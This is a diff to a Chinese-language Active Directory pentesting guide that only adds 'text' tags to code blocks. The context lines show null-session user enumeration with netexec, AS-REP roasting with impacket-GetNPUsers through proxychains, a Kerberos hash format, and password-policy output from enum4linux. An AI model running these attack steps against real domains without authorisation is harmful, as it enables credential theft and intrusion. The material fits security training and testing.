@@ -111,7 +111,7 @@ netexec smb <DC_IP> -u '' -p '' --users
 
 ### 输出示例
 
-```
+```text
 SMB    10.10.10.10  445  DC01  [*] Enumerated 16 users
 SMB    10.10.10.10  445  DC01  Administrator
 SMB    10.10.10.10  445  DC01  svc_backup (BackupPass123)    <-- 密码在描述中
@@ -149,7 +149,7 @@ proxychains4 -q impacket-GetNPUsers -dc-ip <DC_IP> '<DOMAIN>/' \
 
 ### Hash 格式
 
-```
+```text
 $krb5asrep$23$svc_backup@CORP.LOCAL:a8f2e...
 ```
 
@@ -195,7 +195,7 @@ enum4linux -P <DC_IP>
 
 关键参数:
 
-```
+```text
 Minimum password length: 7
 Account lockout threshold: 5       <-- 5 次失败后锁定
 Account lockout duration: 30 min
